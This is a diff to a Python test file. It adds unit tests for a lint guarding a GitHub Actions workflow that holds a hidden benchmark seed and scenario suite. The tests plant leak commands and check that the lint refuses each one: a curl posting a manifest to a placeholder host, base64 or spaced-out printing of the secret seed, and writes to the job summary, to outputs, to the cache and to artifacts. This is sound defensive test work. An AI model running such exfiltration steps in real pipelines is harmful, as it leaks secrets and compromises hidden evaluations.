@@ -71,6 +71,11 @@ def TEXT_OF(doc: dict) -> str:
     return yaml.safe_dump(doc)
 
 
+def workflow_problems(doc: dict) -> list[str]:
+    """Everything the lint refuses about a workflow document."""
+    return upload_problems(doc) + log_problems(doc)
+
+
 class G3HiddenWorkflow(unittest.TestCase):
     def test_it_is_dispatched_by_hand_only_in_the_protected_environment(self) -> None:
         self.assertTrue(TEXT, "no g3-hidden.yml")
@@ -166,6 +171,46 @@ class G3HiddenWorkflow(unittest.TestCase):
 
     def test_no_harness_setting_or_stack_is_named(self) -> None:  # A362, A875, A1233 (the bench pack's name is kept out of .github by packs/tests, A964)
         self.assertNotRegex(TEXT, r"(?i)NOEMA_BENCH_[A-Z_]*=|docker compose|--profile")
+
+
+SHA = "0" * 40
+
+
+class TheLintRefusesWhatItWasNotWrittenFor(unittest.TestCase):  # A2323, SR2 on noema#1941 (finding 2): three leaks a deny-list let through, and more
+    """The real workflow passes; each planted change below leaves the seed or a scenario somewhere a log, a summary, a cache or a network can read it, and the lint must refuse it."""
+
+    def planted(self, mutate: object) -> dict:
+        doc = copy.deepcopy(DOC)
+        mutate(doc)  # type: ignore[operator]
+        return doc
+
+    def test_the_real_workflow_has_no_problem(self) -> None:
+        self.assertEqual(workflow_problems(DOC), [])
+
+    def test_a_spaced_out_seed_printed_by_a_pipe_is_refused(self) -> None:
+        doc = self.planted(lambda d: steps(d)[4].update(run=steps(d)[4]["run"] + '\nprintf "%s" "$NOEMA_HIDDEN_SEED" | sed "s/./& /g"\n'))
+        self.assertNotEqual(workflow_problems(doc), [])
+
+    def test_a_cache_save_of_the_scenario_folder_is_refused(self) -> None:
+        doc = self.planted(lambda d: steps(d).append({"uses": f"actions/cache/save@{SHA}", "with": {"path": "hidden-suite", "key": "k"}}))
+        self.assertNotEqual(workflow_problems(doc), [])
+
+    def test_a_scenario_file_written_to_the_job_summary_is_refused(self) -> None:
+        doc = self.planted(lambda d: steps(d)[4].update(run=steps(d)[4]["run"] + '\npython -m json.tool "$SUITE_DIR/manifest.json" >> "$GITHUB_STEP_SUMMARY"\n'))
+        self.assertNotEqual(workflow_problems(doc), [])
+
+    def test_other_ways_out_are_refused(self) -> None:
+        for mutate in (
+            lambda d: steps(d).append({"run": 'curl -s -d @"$SUITE_DIR/manifest.json" https://example.invalid'}),
+            lambda d: steps(d)[4].update(run=steps(d)[4]["run"] + '\nbase64 "$NOEMA_HIDDEN_SEED"\n'),
+            lambda d: steps(d)[4].update(run=steps(d)[4]["run"] + '\necho "x=$(cat $SUITE_DIR/manifest.json)" >> "$GITHUB_OUTPUT"\n'),
+            lambda d: d["jobs"]["hidden"]["env"].update(EXTRA="${{ secrets.G3_HIDDEN_SEED }}"),
+            lambda d: steps(d)[3].update(env={"NOEMA_HIDDEN_SEED": "${{ secrets.G3_HIDDEN_SEED }}"}),
+            lambda d: steps(d).append({"uses": f"actions/upload-artifact@{SHA}", "with": {"path": "x"}}),
+            lambda d: d.update(env={"A": "b"}),
+        ):
+            with self.subTest(mutate=mutate):
+                self.assertNotEqual(workflow_problems(self.planted(mutate)), [])
 
 
 class LogScan(unittest.TestCase):
